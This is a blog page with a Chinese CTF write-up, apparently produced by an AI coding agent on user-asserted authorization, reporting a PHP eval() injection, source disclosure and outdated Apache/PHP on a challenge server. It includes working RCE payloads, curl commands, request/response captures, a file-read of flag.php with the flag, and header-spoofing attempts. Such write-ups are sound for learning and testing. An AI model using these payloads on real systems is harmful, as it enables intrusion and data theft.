@@ -1,0 +1,902 @@
+
+
+<!DOCTYPE html>
+<html lang="zh-CN" data-default-color-scheme=auto>
+
+
+
+<head>
+  <meta charset="UTF-8">
+
+  <link rel="apple-touch-icon" sizes="76x76" href="/img/fluid.png">
+  <link rel="icon" href="https://kcide.asia/PicGo/20250521164813069.jpg">
+  
+
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=5.0, shrink-to-fit=no">
+  <meta http-equiv="x-ua-compatible" content="ie=edge">
+  
+  <meta name="theme-color" content="#2f4154">
+  <meta name="author" content="XCDH">
+  <meta name="keywords" content="">
+  
+    <meta name="description" content="http:&#x2F;&#x2F;160.202.254.160:19037&#x2F; 漏洞报告   项 内容    测试时间 2026-12-01 11:46–11:52 UTC   测试范围 http:&#x2F;&#x2F;160.202.254.160:19037&#x2F;（单端口）   授权依据 用户 2026-12-01 明确确认：目标在授权范围内，允许只读主动漏洞验证，无额外禁止项   漏洞总数 3（严重 1 &#x2F; 高危 0 &amp;#">
+<meta property="og:type" content="article">
+<meta property="og:title" content="CTF-Day1">
+<meta property="og:url" content="http://example.com/2026/12/01/CTF-Day1/index.html">
+<meta property="og:site_name" content="XCDH">
+<meta property="og:description" content="http:&#x2F;&#x2F;160.202.254.160:19037&#x2F; 漏洞报告   项 内容    测试时间 2026-12-01 11:46–11:52 UTC   测试范围 http:&#x2F;&#x2F;160.202.254.160:19037&#x2F;（单端口）   授权依据 用户 2026-12-01 明确确认：目标在授权范围内，允许只读主动漏洞验证，无额外禁止项   漏洞总数 3（严重 1 &#x2F; 高危 0 &amp;#">
+<meta property="og:locale" content="zh_CN">
+<meta property="article:published_time" content="2026-12-01T08:37:11.000Z">
+<meta property="article:modified_time" content="2026-12-01T14:08:11.426Z">
+<meta property="article:author" content="John Doe">
+<meta property="article:tag" content="复盘">
+<meta name="twitter:card" content="summary_large_image">
+  
+  
+  
+  <title>CTF-Day1 - XCDH</title>
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/twitter-bootstrap/4.6.1/css/bootstrap.min.css" />
+
+
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/github-markdown-css/4.0.0/github-markdown.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/hint.css/2.7.0/hint.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/fancybox/3.5.7/jquery.fancybox.min.css" />
+
+
+
+<!-- 主题依赖的图标库，不要自行修改 -->
+<!-- Do not modify the link that theme dependent icons -->
+
+<link rel="stylesheet" href="//at.alicdn.com/t/c/font_1749284_5i9bdhy70f8.css">
+
+
+
+<link rel="stylesheet" href="//at.alicdn.com/t/c/font_1736178_k526ubmyhba.css">
+
+
+<link  rel="stylesheet" href="/css/main.css" />
+
+
+  <link id="highlight-css" rel="stylesheet" href="/css/highlight.css" />
+  
+    <link id="highlight-css-dark" rel="stylesheet" href="/css/highlight-dark.css" />
+  
+
+
+
+  
+<link rel="stylesheet" href="/css/code-window.css">
+
+
+
+  <script id="fluid-configs">
+    var Fluid = window.Fluid || {};
+    Fluid.ctx = Object.assign({}, Fluid.ctx)
+    var CONFIG = {"hostname":"example.com","root":"/","version":"1.9.8","typing":{"enable":true,"typeSpeed":70,"cursorChar":"_","loop":false,"scope":[]},"anchorjs":{"enable":true,"element":"h1,h2,h3,h4,h5,h6","placement":"left","visible":"hover","icon":""},"progressbar":{"enable":true,"height_px":3,"color":"#29d","options":{"showSpinner":false,"trickleSpeed":100}},"code_language":{"enable":true,"default":"TEXT"},"copy_btn":true,"image_caption":{"enable":true},"image_zoom":{"enable":true,"img_url_replace":["",""]},"toc":{"enable":true,"placement":"right","headingSelector":"h1,h2,h3,h4,h5,h6","collapseDepth":0},"lazyload":{"enable":true,"loading_img":"/img/loading.gif","onlypost":false,"offset_factor":2},"web_analytics":{"enable":false,"follow_dnt":true,"baidu":null,"google":{"measurement_id":null},"tencent":{"sid":null,"cid":null},"leancloud":{"app_id":null,"app_key":null,"server_url":null,"path":"window.location.pathname","ignore_local":false},"umami":{"src":null,"website_id":null,"domains":null,"start_time":"2024-01-01T00:00:00.000Z","token":null,"api_server":null}},"search_path":"/local-search.xml","include_content_in_search":true};
+
+    if (CONFIG.web_analytics.follow_dnt) {
+      var dntVal = navigator.doNotTrack || window.doNotTrack || navigator.msDoNotTrack;
+      Fluid.ctx.dnt = dntVal && (dntVal.startsWith('1') || dntVal.startsWith('yes') || dntVal.startsWith('on'));
+    }
+  </script>
+  <script  src="/js/utils.js" ></script>
+  <script  src="/js/color-schema.js" ></script>
+  
+
+
+  
+<meta name="generator" content="Hexo 7.3.0"></head>
+
+
+<body>
+  
+
+  <header>
+    
+
+<div class="header-inner" style="height: 100vh;">
+  <nav id="navbar" class="navbar fixed-top  navbar-expand-lg navbar-dark scrolling-navbar">
+  <div class="container">
+    <a class="navbar-brand" href="/">
+      <strong>XCDH</strong>
+    </a>
+
+    <button id="navbar-toggler-btn" class="navbar-toggler" type="button" data-toggle="collapse"
+            data-target="#navbarSupportedContent"
+            aria-controls="navbarSupportedContent" aria-expanded="false" aria-label="Toggle navigation">
+      <div class="animated-icon"><span></span><span></span><span></span></div>
+    </button>
+
+    <!-- Collapsible content -->
+    <div class="collapse navbar-collapse" id="navbarSupportedContent">
+      <ul class="navbar-nav ml-auto text-center">
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/" target="_self">
+                <i class="iconfont icon-home-fill"></i>
+                <span>首页</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/archives/" target="_self">
+                <i class="iconfont icon-archive-fill"></i>
+                <span>归档</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/categories/" target="_self">
+                <i class="iconfont icon-category-fill"></i>
+                <span>分类</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/tags/" target="_self">
+                <i class="iconfont icon-tags-fill"></i>
+                <span>标签</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/about/" target="_self">
+                <i class="iconfont icon-user-fill"></i>
+                <span>关于</span>
+              </a>
+            </li>
+          
+        
+        
+          <li class="nav-item" id="search-btn">
+            <a class="nav-link" target="_self" href="javascript:;" data-toggle="modal" data-target="#modalSearch" aria-label="Search">
+              <i class="iconfont icon-search"></i>
+            </a>
+          </li>
+          
+        
+        
+          <li class="nav-item" id="color-toggle-btn">
+            <a class="nav-link" target="_self" href="javascript:;" aria-label="Color Toggle">
+              <i class="iconfont icon-dark" id="color-toggle-icon"></i>
+            </a>
+          </li>
+        
+      </ul>
+    </div>
+  </div>
+</nav>
+
+  
+
+<div id="banner" class="banner" parallax=true
+     style="background: url('/img/beijingtu/3b619ed988f4493bada3aee66bbacae2.jpeg') no-repeat center center; background-size: cover;">
+  <div class="full-bg-img">
+    <div class="mask flex-center" style="background-color: rgba(0, 0, 0, 0.3)">
+      <div class="banner-text text-center fade-in-up">
+        <div class="h2">
+          
+            <span id="subtitle" data-typed-text="CTF-Day1"></span>
+          
+        </div>
+
+        
+          
+  <div class="mt-3">
+    
+    
+      <span class="post-meta">
+        <i class="iconfont icon-date-fill" aria-hidden="true"></i>
+        <time datetime="2026-12-01 16:37" pubdate>
+          2026年12月1日 下午
+        </time>
+      </span>
+    
+  </div>
+
+  <div class="mt-1">
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-chart"></i>
+        
+          1.7k 字
+        
+      </span>
+    
+
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-clock-fill"></i>
+        
+        
+        
+          15 分钟
+        
+      </span>
+    
+
+    
+    
+  </div>
+
+
+        
+      </div>
+
+      
+        <div class="scroll-down-bar">
+          <i class="iconfont icon-arrowdown"></i>
+        </div>
+      
+    </div>
+  </div>
+</div>
+
+</div>
+
+  </header>
+
+  <main>
+    
+      
+
+<div class="container-fluid nopadding-x">
+  <div class="row nomargin-x">
+    <div class="side-col d-none d-lg-block col-lg-2">
+      
+
+    </div>
+
+    <div class="col-lg-8 nopadding-x-md">
+      <div class="container nopadding-x-md" id="board-ctn">
+        <div id="board">
+          <article class="post-content mx-auto">
+            <h1 id="seo-header">CTF-Day1</h1>
+            
+            
+              <div class="markdown-body">
+                
+                <h1 id="http-160-202-254-160-19037-漏洞报告"><a href="#http-160-202-254-160-19037-漏洞报告" class="headerlink" title="http://160.202.254.160:19037/ 漏洞报告"></a><a target="_blank" rel="noopener" href="http://160.202.254.160:19037/">http://160.202.254.160:19037/</a> 漏洞报告</h1><table>
+<thead>
+<tr>
+<th>项</th>
+<th>内容</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>测试时间</td>
+<td>2026-12-01 11:46–11:52 UTC</td>
+</tr>
+<tr>
+<td>测试范围</td>
+<td><a target="_blank" rel="noopener" href="http://160.202.254.160:19037/%EF%BC%88%E5%8D%95%E7%AB%AF%E5%8F%A3%EF%BC%89">http://160.202.254.160:19037/（单端口）</a></td>
+</tr>
+<tr>
+<td>授权依据</td>
+<td>用户 2026-12-01 明确确认：目标在授权范围内，允许只读主动漏洞验证，无额外禁止项</td>
+</tr>
+<tr>
+<td>漏洞总数</td>
+<td>3（严重 1 &#x2F; 高危 0 &#x2F; 中危 0 &#x2F; 低危 1 &#x2F; 信息 1）</td>
+</tr>
+<tr>
+<td>测试人</td>
+<td>Claude Code（白帽测试）</td>
+</tr>
+</tbody></table>
+<hr>
+<h2 id="VULN-001-PHP-eval-代码注入导致远程命令执行（RCE）"><a href="#VULN-001-PHP-eval-代码注入导致远程命令执行（RCE）" class="headerlink" title="VULN-001 PHP eval 代码注入导致远程命令执行（RCE）"></a>VULN-001 PHP eval 代码注入导致远程命令执行（RCE）</h2><table>
+<thead>
+<tr>
+<th>项</th>
+<th>内容</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>类型</td>
+<td>代码注入 &#x2F; eval 注入 → RCE</td>
+</tr>
+<tr>
+<td>等级</td>
+<td><strong>严重</strong></td>
+</tr>
+<tr>
+<td>位置</td>
+<td><code>GET http://160.202.254.160:19037/?hello=</code></td>
+</tr>
+<tr>
+<td>参数</td>
+<td><code>hello</code>（<code>$_REQUEST</code>，GET&#x2F;POST 均可）</td>
+</tr>
+<tr>
+<td>鉴权</td>
+<td>不需要（未授权）</td>
+</tr>
+<tr>
+<td>状态</td>
+<td>已确认</td>
+</tr>
+</tbody></table>
+<h3 id="1-描述"><a href="#1-描述" class="headerlink" title="1. 描述"></a>1. 描述</h3><p>首页源码（经 <code>show_source(__FILE__)</code> 回显）为：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><code class="hljs php"><span class="hljs-meta">&lt;?php</span><br>    <span class="hljs-keyword">include</span> <span class="hljs-string">&quot;flag.php&quot;</span>;<br>    <span class="hljs-variable">$a</span> = @<span class="hljs-variable">$_REQUEST</span>[<span class="hljs-string">&#x27;hello&#x27;</span>];<br>    <span class="hljs-keyword">eval</span>( <span class="hljs-string">&quot;var_dump(<span class="hljs-subst">$a</span>);&quot;</span>);<br>    <span class="hljs-title function_ invoke__">show_source</span>(<span class="hljs-keyword">__FILE__</span>);<br><span class="hljs-meta">?&gt;</span><br></code></pre></td></tr></table></figure>
+
+<p>用户输入 <code>hello</code> 被直接拼接进 <code>eval(&quot;var_dump($a);&quot;)</code>。通过闭合 <code>var_dump(</code> 并注释尾部，可执行任意 PHP 代码及系统命令，以 Web 服务账户 <code>www-data</code> 权限运行。</p>
+<h3 id="2-复现步骤"><a href="#2-复现步骤" class="headerlink" title="2. 复现步骤"></a>2. 复现步骤</h3><ol>
+<li>访问 <code>/?hello=7*7</code>，页面顶部返回 <code>int(49)</code>，证明输入进入 eval 求值。</li>
+<li>访问 <code>/?hello=phpversion()</code>，返回 <code>string(16) &quot;5.5.9-1ubuntu4.6&quot;</code>，证明可调用任意 PHP 函数。</li>
+<li>访问 <code>/?hello=1);system(&#39;id&#39;);//</code>，返回 <code>uid=33(www-data) gid=33(www-data) groups=33(www-data)</code>，证明系统命令执行。</li>
+</ol>
+<blockquote>
+<p>本步骤仅执行 <code>id</code>（只读），未执行任何写操作、未落地文件；flag 读取为后续独立步骤（见第 9 节，只读）。</p>
+</blockquote>
+<h3 id="3-请求包"><a href="#3-请求包" class="headerlink" title="3. 请求包"></a>3. 请求包</h3><figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/?hello=1);system(&#x27;id&#x27;);//</span> <span class="hljs-meta">HTTP/1.1</span><br><span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>160.202.254.160:19037<br><span class="hljs-attribute">User-Agent</span><span class="hljs-punctuation">: </span>curl/8.x<br><span class="hljs-attribute">Accept</span><span class="hljs-punctuation">: </span>*/*<br><span class="hljs-attribute">Connection</span><span class="hljs-punctuation">: </span>close<br></code></pre></td></tr></table></figure>
+
+<h3 id="4-响应包（关键部分）"><a href="#4-响应包（关键部分）" class="headerlink" title="4. 响应包（关键部分）"></a>4. 响应包（关键部分）</h3><figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><code class="hljs http"><span class="hljs-meta">HTTP/1.1</span> <span class="hljs-number">200</span> OK<br><span class="hljs-attribute">Date</span><span class="hljs-punctuation">: </span>Tue, 01 Dec 2026 11:47:xx GMT<br><span class="hljs-attribute">Server</span><span class="hljs-punctuation">: </span>Apache/2.4.7 (Ubuntu)<br><span class="hljs-attribute">X-Powered-By</span><span class="hljs-punctuation">: </span>PHP/5.5.9-1ubuntu4.6<br><span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>text/html<br><span class="hljs-attribute">Content-Length</span><span class="hljs-punctuation">: </span>1050<br><span class="hljs-attribute">Connection</span><span class="hljs-punctuation">: </span>close<br><br><span class="language-routeros">int(1)</span><br><span class="language-routeros"><span class="hljs-attribute">uid</span>=33(www-data) <span class="hljs-attribute">gid</span>=33(www-data) <span class="hljs-attribute">groups</span>=33(www-data)</span><br><span class="language-routeros">&amp;lt;?php <span class="hljs-built_in">..</span>. eval( <span class="hljs-string">&quot;var_dump(<span class="hljs-variable">$a</span>);&quot;</span>); <span class="hljs-built_in">..</span>. ?&amp;gt;</span><br></code></pre></td></tr></table></figure>
+
+<h3 id="5-攻击-Payload-工具命令"><a href="#5-攻击-Payload-工具命令" class="headerlink" title="5. 攻击 Payload &#x2F; 工具命令"></a>5. 攻击 Payload &#x2F; 工具命令</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-comment"># 1) 算术求值证明（无副作用）</span><br>curl -sk <span class="hljs-string">&quot;http://160.202.254.160:19037/?hello=7*7&quot;</span><br><br><span class="hljs-comment"># 2) 任意 PHP 函数调用</span><br>curl -sk <span class="hljs-string">&quot;http://160.202.254.160:19037/?hello=phpversion()&quot;</span><br><br><span class="hljs-comment"># 3) 系统命令执行（仅只读 id）</span><br>curl -sk <span class="hljs-string">&quot;http://160.202.254.160:19037/?hello=1);system(&#x27;id&#x27;);//&quot;</span><br><br><span class="hljs-comment"># 等价 URL 编码形式</span><br>curl -sk <span class="hljs-string">&quot;http://160.202.254.160:19037/?hello=1%29%3Bsystem%28%27id%27%29%3B%2F%2F&quot;</span><br></code></pre></td></tr></table></figure>
+
+<h3 id="6-危害说明"><a href="#6-危害说明" class="headerlink" title="6. 危害说明"></a>6. 危害说明</h3><p>未授权攻击者可在服务器上以 <code>www-data</code> 身份执行任意 PHP 代码与系统命令，完全控制该 Web 应用：读取&#x2F;篡改应用数据、横向探测服务器环境、写入文件（本次未执行）。属于可直接 RCE 的严重漏洞。</p>
+<h3 id="7-修复建议"><a href="#7-修复建议" class="headerlink" title="7. 修复建议"></a>7. 修复建议</h3><ol>
+<li><strong>根本修复</strong>：删除 <code>eval</code>，不要对用户输入做动态求值。</li>
+<li>若必须计算，使用白名单解析（如数字运算用受限表达式解析器），并做类型&#x2F;范围校验。</li>
+<li>关闭 <code>show_source</code> 源码回显。</li>
+<li>禁用 <code>system/exec/shell_exec/passthru</code> 等危险函数（<code>disable_functions</code>）。</li>
+</ol>
+<h3 id="8-证据"><a href="#8-证据" class="headerlink" title="8. 证据"></a>8. 证据</h3><ul>
+<li>探测时间戳：2026-12-01 11:47 UTC</li>
+<li>原始响应：<code>int(49)</code> &#x2F; <code>string(16) &quot;5.5.9-1ubuntu4.6&quot;</code> &#x2F; <code>uid=33(www-data)</code></li>
+</ul>
+<h3 id="9-影响验证：只读读取-flag-php-源码"><a href="#9-影响验证：只读读取-flag-php-源码" class="headerlink" title="9. 影响验证：只读读取 flag.php 源码"></a>9. 影响验证：只读读取 flag.php 源码</h3><p>利用同一注入点读取服务器文件（只读，未落地任何文件）：</p>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/?hello=1);echo</span> base64_encode(file_get_contents(&#x27;flag.php&#x27;));// <span class="hljs-string">HTTP/1.1</span><br><span class="hljs-string">Host:</span> 160.202.254.160:19037<br></code></pre></td></tr></table></figure>
+
+<p>响应为 <code>int(1)</code> + base64 字符串（后接页面源码），解码后得到 <code>flag.php</code> 源码：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs php"><span class="hljs-meta">&lt;?php</span><br>	<span class="hljs-variable">$flag</span> = <span class="hljs-string">&#x27;Too Young Too Simple&#x27;</span>;<br>	<span class="hljs-comment"># echo $flag;</span><br>	<span class="hljs-comment"># flag&#123;3befb7d28be4d821f29555564298e72e&#125;;</span><br><span class="hljs-meta">?&gt;</span><br></code></pre></td></tr></table></figure>
+
+<ul>
+<li><code>get_defined_vars()</code> 显示运行时 <code>$flag = &quot;Too Young Too Simple&quot;</code>（诱饵）</li>
+<li>真实 flag 以注释形式硬编码：<code>flag&#123;3befb7d28be4d821f29555564298e72e&#125;</code></li>
+<li>该结果同时证明 RCE 具备任意文件读取能力</li>
+</ul>
+<p>复现命令：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs bash">curl -sk -G --data-urlencode <span class="hljs-string">&quot;hello=1);echo base64_encode(file_get_contents(&#x27;flag.php&#x27;));//&quot;</span> \<br>  <span class="hljs-string">&quot;http://160.202.254.160:19037/&quot;</span> | grep -oE <span class="hljs-string">&#x27;[A-Za-z0-9+/=]&#123;40,&#125;&#x27;</span> | <span class="hljs-built_in">head</span> -1 | <span class="hljs-built_in">base64</span> -d<br></code></pre></td></tr></table></figure>
+
+<ul>
+<li>时间戳：2026-12-01 11:52 UTC</li>
+</ul>
+<hr>
+<h2 id="VULN-002-页面回显服务端源码（信息泄露）"><a href="#VULN-002-页面回显服务端源码（信息泄露）" class="headerlink" title="VULN-002 页面回显服务端源码（信息泄露）"></a>VULN-002 页面回显服务端源码（信息泄露）</h2><table>
+<thead>
+<tr>
+<th>项</th>
+<th>内容</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>类型</td>
+<td>源码泄露</td>
+</tr>
+<tr>
+<td>等级</td>
+<td>低危</td>
+</tr>
+<tr>
+<td>位置</td>
+<td><code>GET http://160.202.254.160:19037/</code></td>
+</tr>
+<tr>
+<td>参数</td>
+<td>无</td>
+</tr>
+<tr>
+<td>鉴权</td>
+<td>不需要</td>
+</tr>
+<tr>
+<td>状态</td>
+<td>已确认</td>
+</tr>
+</tbody></table>
+<h3 id="1-描述-1"><a href="#1-描述-1" class="headerlink" title="1. 描述"></a>1. 描述</h3><p>首页通过 <code>show_source(__FILE__)</code> 将自身 PHP 源码高亮输出，任何未授权访问者均可看到服务端实现，直接暴露 <code>eval</code> 注入点与 <code>include &quot;flag.php&quot;</code> 路径。</p>
+<h3 id="2-复现步骤-1"><a href="#2-复现步骤-1" class="headerlink" title="2. 复现步骤"></a>2. 复现步骤</h3><ol>
+<li>直接访问首页，无需任何参数。</li>
+<li>响应正文即为带语法高亮的 PHP 源码。</li>
+</ol>
+<h3 id="3-请求包-1"><a href="#3-请求包-1" class="headerlink" title="3. 请求包"></a>3. 请求包</h3><figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/</span> <span class="hljs-meta">HTTP/1.1</span><br><span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>160.202.254.160:19037<br></code></pre></td></tr></table></figure>
+
+<h3 id="4-响应包（关键部分）-1"><a href="#4-响应包（关键部分）-1" class="headerlink" title="4. 响应包（关键部分）"></a>4. 响应包（关键部分）</h3><figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><code class="hljs http"><span class="hljs-meta">HTTP/1.1</span> <span class="hljs-number">200</span> OK<br><span class="hljs-attribute">Server</span><span class="hljs-punctuation">: </span>Apache/2.4.7 (Ubuntu)<br><span class="hljs-attribute">X-Powered-By</span><span class="hljs-punctuation">: </span>PHP/5.5.9-1ubuntu4.6<br><span class="hljs-attribute">Content-Length</span><span class="hljs-punctuation">: </span>989<br><br><span class="language-lasso">&lt;code&gt;&lt;span style=<span class="hljs-string">&quot;color: #000000&quot;</span>&gt;</span><br><span class="language-lasso"><span class="hljs-params">...</span> include <span class="hljs-string">&quot;flag.php&quot;</span>; <span class="hljs-params">...</span> eval( <span class="hljs-string">&quot;var_dump($a);&quot;</span>); <span class="hljs-params">...</span> show_source(__FILE__); <span class="hljs-params">...</span></span><br><span class="language-lasso">&lt;/code&gt;</span><br></code></pre></td></tr></table></figure>
+
+<h3 id="5-攻击-Payload-工具命令-1"><a href="#5-攻击-Payload-工具命令-1" class="headerlink" title="5. 攻击 Payload &#x2F; 工具命令"></a>5. 攻击 Payload &#x2F; 工具命令</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">curl -sk <span class="hljs-string">&quot;http://160.202.254.160:19037/&quot;</span><br></code></pre></td></tr></table></figure>
+
+<h3 id="6-危害说明-1"><a href="#6-危害说明-1" class="headerlink" title="6. 危害说明"></a>6. 危害说明</h3><p>泄露服务端代码逻辑，帮助攻击者快速定位注入点（本例直接暴露 eval）。</p>
+<h3 id="7-修复建议-1"><a href="#7-修复建议-1" class="headerlink" title="7. 修复建议"></a>7. 修复建议</h3><p>移除生产环境的 <code>show_source</code> 调用；开启 <code>display_errors=Off</code>。</p>
+<h3 id="8-证据-1"><a href="#8-证据-1" class="headerlink" title="8. 证据"></a>8. 证据</h3><ul>
+<li>时间戳：2026-12-01 11:46 UTC</li>
+</ul>
+<hr>
+<h2 id="VULN-003-组件版本过旧（Apache-2-4-7-PHP-5-5-9）"><a href="#VULN-003-组件版本过旧（Apache-2-4-7-PHP-5-5-9）" class="headerlink" title="VULN-003 组件版本过旧（Apache 2.4.7 &#x2F; PHP 5.5.9）"></a>VULN-003 组件版本过旧（Apache 2.4.7 &#x2F; PHP 5.5.9）</h2><table>
+<thead>
+<tr>
+<th>项</th>
+<th>内容</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>类型</td>
+<td>过时组件 &#x2F; 版本泄露</td>
+</tr>
+<tr>
+<td>等级</td>
+<td>信息</td>
+</tr>
+<tr>
+<td>位置</td>
+<td>HTTP 响应头</td>
+</tr>
+<tr>
+<td>参数</td>
+<td>—</td>
+</tr>
+<tr>
+<td>鉴权</td>
+<td>不需要</td>
+</tr>
+<tr>
+<td>状态</td>
+<td>已确认（仅指纹，未做 CVE 利用）</td>
+</tr>
+</tbody></table>
+<h3 id="1-描述-2"><a href="#1-描述-2" class="headerlink" title="1. 描述"></a>1. 描述</h3><p>响应头与 <code>phpversion()</code> 输出表明：</p>
+<ul>
+<li><code>Server: Apache/2.4.7 (Ubuntu)</code> —— Ubuntu 14.04 时代版本，已停止维护</li>
+<li><code>X-Powered-By: PHP/5.5.9-1ubuntu4.6</code> —— PHP 5.5 系列，已 EOL</li>
+</ul>
+<p>存在已知历史 CVE 风险。本次按红线仅做版本识别，未进行任何 CVE 利用或上传测试。</p>
+<h3 id="2-复现步骤-2"><a href="#2-复现步骤-2" class="headerlink" title="2. 复现步骤"></a>2. 复现步骤</h3><ol>
+<li>读取任意响应头。</li>
+<li>或访问 <code>/?hello=phpversion()</code>（依赖 VULN-001）。</li>
+</ol>
+<h3 id="3-请求包-2"><a href="#3-请求包-2" class="headerlink" title="3. 请求包"></a>3. 请求包</h3><figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/</span> <span class="hljs-meta">HTTP/1.1</span><br><span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>160.202.254.160:19037<br></code></pre></td></tr></table></figure>
+
+<h3 id="4-响应包（关键部分）-2"><a href="#4-响应包（关键部分）-2" class="headerlink" title="4. 响应包（关键部分）"></a>4. 响应包（关键部分）</h3><figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><code class="hljs http"><span class="hljs-meta">HTTP/1.1</span> <span class="hljs-number">200</span> OK<br><span class="hljs-attribute">Server</span><span class="hljs-punctuation">: </span>Apache/2.4.7 (Ubuntu)<br><span class="hljs-attribute">X-Powered-By</span><span class="hljs-punctuation">: </span>PHP/5.5.9-1ubuntu4.6<br></code></pre></td></tr></table></figure>
+
+<h3 id="5-攻击-Payload-工具命令-2"><a href="#5-攻击-Payload-工具命令-2" class="headerlink" title="5. 攻击 Payload &#x2F; 工具命令"></a>5. 攻击 Payload &#x2F; 工具命令</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs bash">curl -skI <span class="hljs-string">&quot;http://160.202.254.160:19037/&quot;</span><br>curl -sk <span class="hljs-string">&quot;http://160.202.254.160:19037/?hello=phpversion()&quot;</span><br></code></pre></td></tr></table></figure>
+
+<h3 id="6-危害说明-2"><a href="#6-危害说明-2" class="headerlink" title="6. 危害说明"></a>6. 危害说明</h3><p>过时组件可能包含公开 N-Day 漏洞，攻击面扩大。</p>
+<h3 id="7-修复建议-2"><a href="#7-修复建议-2" class="headerlink" title="7. 修复建议"></a>7. 修复建议</h3><p>升级至受支持的 Apache &#x2F; PHP 版本；隐藏 <code>Server</code> 与 <code>X-Powered-By</code> 头。</p>
+<h3 id="8-证据-2"><a href="#8-证据-2" class="headerlink" title="8. 证据"></a>8. 证据</h3><ul>
+<li>时间戳：2026-12-01 11:46 UTC</li>
+</ul>
+<hr>
+<h2 id="测试过程记录（S1）"><a href="#测试过程记录（S1）" class="headerlink" title="测试过程记录（S1）"></a>测试过程记录（S1）</h2><table>
+<thead>
+<tr>
+<th>检查项</th>
+<th>结果</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>5 个随机路径探针</td>
+<td>均 404，Apache 默认页，响应差异仅反射路径（<code>404Mw</code>），无软 404</td>
+</tr>
+<tr>
+<td>首页</td>
+<td>200，989 字节，回显 PHP 源码</td>
+</tr>
+<tr>
+<td>404 分类</td>
+<td><code>404Mw</code>（Apache 默认 404）</td>
+</tr>
+<tr>
+<td>SPA 判定</td>
+<td>否，单文件 PHP</td>
+</tr>
+<tr>
+<td>框架指纹</td>
+<td>Apache 2.4.7 &#x2F; PHP 5.5.9-1ubuntu4.6</td>
+</tr>
+<tr>
+<td>敏感路径</td>
+<td><code>/flag.php</code> 200&#x2F;0 字节；<code>/.git/HEAD</code>、<code>/phpinfo.php</code>、<code>/robots.txt</code> 404；<code>/server-status</code> 403</td>
+</tr>
+<tr>
+<td>信号</td>
+<td>EXPr&#x2F;代码注入、源码泄露、过时组件、404Mw（≥3，进入 S2）</td>
+</tr>
+</tbody></table>
+<hr>
+<h2 id="待确认线索"><a href="#待确认线索" class="headerlink" title="待确认线索"></a>待确认线索</h2><ul>
+<li><code>/server-status</code> 返回 403（mod_status 启用但仅限本地）；已测试 <code>X-Forwarded-For</code> &#x2F; <code>X-Real-IP: 127.0.0.1</code>，仍 403，未绕过。</li>
+<li>过时 Apache&#x2F;PHP 的 N-Day 适配性 → 未测试（红线：不越界利用）。</li>
